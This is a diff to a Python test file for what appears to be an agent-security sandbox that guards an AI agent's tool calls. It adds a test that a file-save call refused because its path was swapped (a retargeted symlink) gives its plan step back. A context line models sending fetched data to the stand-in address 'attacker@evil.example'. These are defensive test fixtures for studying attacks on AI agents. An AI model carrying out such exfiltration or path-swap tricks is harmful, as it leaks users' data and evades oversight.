@@ -114,3 +114,19 @@ def test_monitor_records_flow_findings_without_blocking():
     _fetched(guard, s)
     d = guard.authorize(_send("attacker@evil.example"), s)
     assert d.allowed and d.would_block
+
+
+def test_a_call_refused_after_commit_gives_its_plan_step_back(tmp_path, monkeypatch):
+    from agentsec.sandbox import ToolDenied
+
+    tools = {"save": {"args": {"path": {"type": "path", "roots": [str(tmp_path)]}}}}
+    guard = ToolGuard(Policy.from_dict({"tools": tools}))
+    plan = PlanState(validate([Step("s", "save", {"path": str(tmp_path / "a")})], {"save"}))
+    s = Session(plan=plan)
+    call = ToolCall(name="save", arguments={"path": str(tmp_path / "a")})
+    # The path changes between the check and the call (a retargeted symlink, say).
+    monkeypatch.setattr("agentsec.sandbox.guard.check_path", lambda v, r: (["moved"], v))
+    with pytest.raises(ToolDenied):
+        guard.execute(call, lambda path: "ok", s)
+    monkeypatch.undo()
+    assert guard.execute(call, lambda path: "ok", s) == "ok"  # the step is still there
